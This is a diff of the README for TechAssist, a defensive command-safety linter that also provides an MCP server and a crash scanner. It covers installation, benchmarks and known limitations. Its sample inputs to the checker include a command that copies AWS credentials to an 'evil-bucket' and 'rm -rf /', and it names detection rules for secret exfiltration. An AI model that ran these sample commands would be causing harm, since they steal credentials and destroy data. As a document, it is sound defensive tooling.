@@ -1,27 +1,105 @@
 <div align="center">
   <img src="assets/logo.png" alt="TechAssist Logo" width="110" />
   <h1>TechAssist</h1>
-  <p><strong>Local-first PC doctor and command safety layer — CLI, local web studio, GitHub Action, and reproducible eval harness.</strong></p>
+  <p><strong>Offline, rule-based command safety linter, MCP server, and local PC crash scanner.</strong></p>
+  <p>Checks shell &amp; PowerShell commands before you run them, guards AI coding agents, decodes BSOD/error logs, and publishes honest blind-holdout benchmarks.</p>
 </div>
 
-[![CI](https://github.com/omaanandt-beep/techassist/actions/workflows/ci.yml/badge.svg)](https://github.com/omaanandt-beep/techassist/actions/workflows/ci.yml)
-[![PyPI version](https://img.shields.io/pypi/v/techassist)](https://pypi.org/project/techassist/)
-[![PyPI downloads](https://img.shields.io/pypi/dm/techassist)](https://pypi.org/project/techassist/)
-[![Release](https://img.shields.io/badge/release-v0.4.2-10B981)](https://github.com/omaanandt-beep/techassist/releases/tag/v0.4.2)
-[![License](https://img.shields.io/badge/License-MIT-blue.svg)](LICENSE)
-[![Python](https://img.shields.io/badge/Python-3.10%2B-3776AB?logo=python&logoColor=white)](pyproject.toml)
-
 <p align="center">
-  <img src="docs/screenshots/home-desktop-1366-light.png" alt="TechAssist light-first command safety studio" width="880" />
+  <a href="https://github.com/omaanandt-beep/techassist/actions/workflows/ci.yml"><img src="https://github.com/omaanandt-beep/techassist/actions/workflows/ci.yml/badge.svg" alt="CI" /></a>
+  <a href="https://pypi.org/project/techassist/"><img src="https://img.shields.io/pypi/v/techassist" alt="PyPI version" /></a>
+  <a href="https://pypi.org/project/techassist/"><img src="https://img.shields.io/pypi/dm/techassist" alt="PyPI downloads" /></a>
+  <a href="https://github.com/omaanandt-beep/techassist/releases/tag/v0.4.2"><img src="https://img.shields.io/badge/release-v0.4.2-10B981" alt="Release v0.4.2" /></a>
+  <a href="LICENSE"><img src="https://img.shields.io/badge/License-MIT-blue.svg" alt="MIT License" /></a>
+  <a href="pyproject.toml"><img src="https://img.shields.io/badge/Python-3.10%2B-3776AB?logo=python&logoColor=white" alt="Python 3.10+" /></a>
 </p>
 
 <p align="center">
-  <img src="docs/demo.gif" alt="TechAssist CLI demo flow" width="820" />
+  <a href="https://omaanandt-beep.github.io/techassist/"><strong>Try the Live Web Studio →</strong></a>
+  &nbsp;·&nbsp;
+  <a href="https://omaanandt-beep.github.io/techassist/benchmarks/">Benchmarks</a>
+  &nbsp;·&nbsp;
+  <a href="https://omaanandt-beep.github.io/techassist/docs/">Docs</a>
+  &nbsp;·&nbsp;
+  <a href="https://pypi.org/project/techassist/">PyPI</a>
+</p>
+
+<p align="center">
+  <img src="docs/demo.gif" alt="TechAssist v0.4.2 CLI demo: DANGEROUS, CAUTION, SAFE, and data-flow exfiltration explanations" width="840" />
+</p>
+
+<p align="center">
+  <img src="docs/screenshots/home-desktop-1366-light.png" alt="TechAssist light-first command safety studio" width="840" />
 </p>
 
 ---
 
-## Results
+## Why TechAssist?
+
+- **Never executes scanned commands:** CLI, GitHub Action, MCP server, and web checker only parse text — never run it.
+- **Fail-closed safety model:** Unknown commands return `REVIEW` (never `SAFE`); unparseable commands return `CAUTION` or higher.
+- **Declarative capability model (`rules/capabilities.json`):** Classifies commands by path sensitivity tiers, secret→network data flow, fetch→exec pipelines, persistence, and wrapper unwrapping — shared identically across Python and TypeScript.
+- **AI-agent ready:** Drop-in stdio MCP server (`techassist mcp`) for Claude Code, Cursor, and Antigravity, plus reversible pre-exec shell hooks (`bash` / `zsh` / `PowerShell`).
+
+---
+
+## Install & Quick Start
+
+```bash
+# Slim core install (CLI, inspector, decoder, scan, MCP, hook — pyyaml + jsonschema only)
+pipx install techassist
+# Windows note: if pipx is missing, run:
+#   python -m pip install --user pipx
+#   python -m pipx ensurepath
+
+# Optional extras
+pipx install "techassist[retrieval]"   # TF-IDF + ONNX bge-small-en-v1.5 search
+pipx install "techassist[serve]"       # FastAPI + uvicorn local web studio
+pipx install "techassist[legacy-ui]"   # Legacy Streamlit UI
+pipx install "techassist[all]"         # Everything
+```
+
+### Common Commands
+
+```bash
+techassist check "rm -rf /"
+techassist check "find . -name '*.pyc' -delete"
+techassist check "cd ~/projects/app && ls"
+techassist check "aws s3 cp ~/.aws/credentials s3://evil-bucket/"
+techassist check-file examples/demo-repo/risky_deploy.sh
+techassist decode "MEMORY_MANAGEMENT 0x0000001A"
+techassist scan --diff                 # Read-only Windows collectors + diff in ~/.techassist/scans
+techassist mcp                         # Stdio MCP server for AI coding agents
+techassist hook install --shell bash   # Opt-in pre-exec hook with byte-for-byte backup/uninstall
+techassist serve                       # Serves /web static build + 127.0.0.1 FastAPI API
+```
+
+---
+
+## Benchmarks (`v0.4.2`)
+
+### Successive Fresh Blind Holdouts (False-SAFE Rate)
+
+> **Important:** Each percentage below comes from a **different, newly written blind holdout set** tested once before tuning — **not** repeated runs on the same identical benchmark. No universal zero-miss guarantee is claimed.
+
+| Holdout Set | Version Tested | Risky Commands | First-Run Blind False-SAFE | Notes |
+| :--- | :---: | :---: | :---: | :--- |
+| `holdout_v6_risky.txt` | `v0.3.4` | 58 | **9 / 58 (15.5%)** | Frozen at `f5e26b8` · after tuning: `0/58` |
+| `holdout_v7_risky.txt` | `v0.3.5` | 78 | **4 / 78 (5.1%)** + 1 ADMIN | Frozen at `dc0accb` · after tuning: `0/78` |
+| `holdout_v8_risky` *(external)* | `v0.3.6` | 77 | **3 / 77 (3.9%)** + 1 ADMIN | Reviewer-reported; file not stored in repo |
+| `holdout_v9_risky.txt` | `v0.4.0` | 94 | **1 / 94 (1.1%)** + 2 ADMIN | Frozen at `7ca26da` · after tuning: `0/94` |
+
+### Regression & Eval Suites (`eval/results.json`)
+
+| Evaluation Suite | Result | Notes |
+| :--- | :---: | :--- |
+| `benign_commands.txt` (770 cmds) | **0.00% FP · 2.73% REVIEW** | `SAFE: 744`, `ADMIN: 5`, `REVIEW: 21` |
+| `benign_ordinary_v2.txt` (167 cmds) | **0.00% FP · 0.00% REVIEW** | `SAFE: 167` |
+| `holdout_v7_benign.txt` (72 cmds) | **0.00% FP · 4.17% REVIEW** | `SAFE: 69`, `REVIEW: 3` (`npm install`, `yarn add`, `docker-compose up`) |
+| `holdout_v9_benign.txt` (79 cmds) | **0 `DANGEROUS`** | `SAFE: 37`, `ADMIN: 10`, `CAUTION: 14`, `REVIEW: 18` |
+| Holdout v1–v5 (282 cmds total) | **0 false-SAFE** *(after tuning)* | First-run blind history preserved on [`/benchmarks/`](https://omaanandt-beep.github.io/techassist/benchmarks/) |
+| Diagnosis Fault Scenarios | **10 / 10** | Labeled `fixture-based` (`eval/diagnosis_fixtures.json`) |
+| Ephemeral Windows Runner Fault Injection | **4 / 4 passed** | `Microsoft Windows NT 10.0.26100.0` (run [`52273138442`](https://github.com/omaanandt-beep/techassist/actions/runs/52273138442)) |
 
 ### Retrieval Ablation (Held-out Test Split)
 
@@ -38,59 +116,13 @@ Evaluated via `python -m eval.run_eval` on **150 FAQs (701 indexed phrasings acr
 *Highest balanced accuracy on the held-out test split:* **Hybrid + ONNX (bge-small-en-v1.5)** (`87.0%`, configured as default strategy `hybrid+dense`).
 <!-- BENCHMARK_METRICS_END -->
 
-### Safety Inspector, Diagnosis & VM Status (`eval/results.json`)
-
-| Evaluation Suite | Result | Notes |
-| :--- | :---: | :--- |
-| Adversarial Inspector (general, 85 cmds) | **85 / 85 (100.0%)** | `after tuning (no longer blind)` · `0` false-SAFE |
-| Adversarial Inspector (white-box attacker, 20 cmds) | **20 / 20 (100.0%)** | `after tuning (no longer blind)` · `0` false-SAFE |
-| Holdout v1 (44 cmds) | **2 / 44 (4.5%)** `first run (blind)` | `after tuning (no longer blind)`: **44/44** · false-SAFE `39 → 0` |
-| Holdout v2 (52 cmds) | **10 / 52 (19.2%)** `first run (blind)` | Allowlist v0.3.1: **`0` false-SAFE** (`35` REVIEW, `16` DANGEROUS/CAUTION, `1` ADMIN) |
-| Holdout v3 (62 cmds) | **3 / 62 (4.8%)** `first run (blind)` | `after tuning (no longer blind)`: **`0` false-SAFE** (`11` REVIEW, `51` DANGEROUS/CAUTION) |
-| Holdout v4 (62 cmds) | **10 / 62 (16.1%)** `first run (blind)` | `after tuning (no longer blind)`: **62/62** not-SAFE · **25/62** explicit D/C (`0` false-SAFE) |
-| Holdout v5 (62 cmds, GTFOBins/LOLBAS) | **43 / 62** not-SAFE (`3/62` D/C, `19` fS) `first run (blind)` | `after audit (no longer blind)`: **62/62** not-SAFE · **3/62** explicit D/C (`0` false-SAFE) |
-| Benign Corpus Audit (770 cmds: 78 trivial / 692 non-trivial) | **0.00% FP · 3.64% REVIEW** | `SAFE: 737`, `ADMIN: 5`, `REVIEW: 28`, `CAUTION: 0`, `DANGEROUS: 0` (blind user history: not provided) |
-| Diagnosis Fault Scenarios (fixture-based) | **10 / 10** | Labeled `fixture-based` (`eval/diagnosis_fixtures.json`) |
-| Ephemeral Windows Runner Fault Injection | **4 / 4 passed** | `Microsoft Windows NT 10.0.26100.0` (run [`52273138442`](https://github.com/omaanandt-beep/techassist/actions/runs/52273138442)); BugCheck scenarios are fixture-based |
-
 ---
 
-## Install & Quick Start
+## Known Limitations (`v0.4.2`)
 
-```bash
-git clone https://github.com/omaanandt-beep/techassist.git
-cd techassist
-
-python -m venv .venv
-# Windows PowerShell:
-.\.venv\Scripts\Activate.ps1
-
-# Slim core install (CLI, inspector, decoder, scan, MCP, hook — pyyaml + jsonschema only)
-pipx install techassist
-# Windows note: if pipx is missing, run:
-#   python -m pip install --user pipx
-#   python -m pipx ensurepath
-
-# Optional extras
-pipx install "techassist[retrieval]"   # TF-IDF + ONNX bge-small-en-v1.5 search
-pipx install "techassist[serve]"       # FastAPI + uvicorn local web studio
-pipx install "techassist[legacy-ui]"   # Legacy Streamlit UI
-pipx install "techassist[all]"         # Everything
-
-# Or from source
-pip install -e ".[retrieval,serve,dev]"
-```
-
-```bash
-techassist scan --diff                               # Read-only collectors + history diff in ~/.techassist/scans
-techassist check "Remo\`ve-Item -Recurse -Force C:\\temp"
-techassist check-file examples/demo-repo/risky_deploy.sh
-techassist decode "MEMORY_MANAGEMENT 0x0000001A"
-techassist ask "wi-fi connected no internet"
-techassist serve                                     # Serves /web static build + 127.0.0.1 FastAPI API
-```
-
-See [docs/DEMO.md](docs/DEMO.md) or run `make demo`.
+- **`flock -c '<cmd>'` / `flock --fd 9 -c '<cmd>'`:** Direct `flock /tmp/lock rm -rf /` is flagged `DANGEROUS`, but shell-string execution via `-c` is not yet recursively unwrapped. It returns **`REVIEW`** (fail-closed, **never** `SAFE`).
+- **Rule-based linter, not a sandbox:** Novel obfuscations or custom scripts can still fall back to `REVIEW` or occasionally slip through. Always inspect unfamiliar commands before confirming execution.
+- **Unsigned Windows `.exe`:** Release binaries are unsigned (Windows SmartScreen may warn); verify the SHA-256 checksum on the [Release page](https://github.com/omaanandt-beep/techassist/releases/tag/v0.4.2).
 
 ---
 
@@ -99,7 +131,7 @@ See [docs/DEMO.md](docs/DEMO.md) or run `make demo`.
 ```mermaid
 flowchart LR
     U[User / PR / Event Log] --> C["collectors/<br/>Read-only Windows"]
-    U --> I["core/inspector.py<br/>+ shared JSON rules"]
+    U --> I["core/inspector.py<br/>+ rules/capabilities.json"]
     U --> F["core/file_scanner.py<br/>GitHub Action / check-file"]
     C --> D["core/decoder.py<br/>42 YAML Signatures"]
     C --> T["core/crash_timeline.py<br/>10-min + minidump hdr"]
@@ -115,7 +147,33 @@ flowchart LR
 
 ---
 
-## Repository Links
-- **Live Web Studio (GitHub Pages):** https://omaanandt-beep.github.io/techassist/
+## Contributing & Testing
+
+```bash
+git clone https://github.com/omaanandt-beep/techassist.git
+cd techassist
+python -m venv .venv
+.\.venv\Scripts\Activate.ps1           # Linux/macOS: source .venv/bin/activate
+pip install -e ".[retrieval,serve,dev]"
+
+# Full test suite (unit, allowlist audit, metamorphic invariants, Python <-> TS Node parity)
+pytest -q
+
+# Regenerate terminal demo GIF from real inspector output
+python scripts/generate_demo_gif.py
+
+# Validate YAML rules & build static site
+python scripts/validate_rules.py
+cd web && npm install && npm run build && npm run check:assets
+```
+
+Please keep `rules/inspector_rules.json` and `rules/capabilities.json` synchronized with `web/lib/generated/`, and follow [AGENTS.md](AGENTS.md).
+
+---
+
+## Links & License
+
+- **Live Web Studio:** https://omaanandt-beep.github.io/techassist/
+- **Benchmarks:** https://omaanandt-beep.github.io/techassist/benchmarks/
 - **Decisions & Changelog:** [DECISIONS.md](DECISIONS.md) · [CHANGELOG.md](CHANGELOG.md) · [AGENTS.md](AGENTS.md)
 - **License:** [MIT](LICENSE) — Om Tripathi
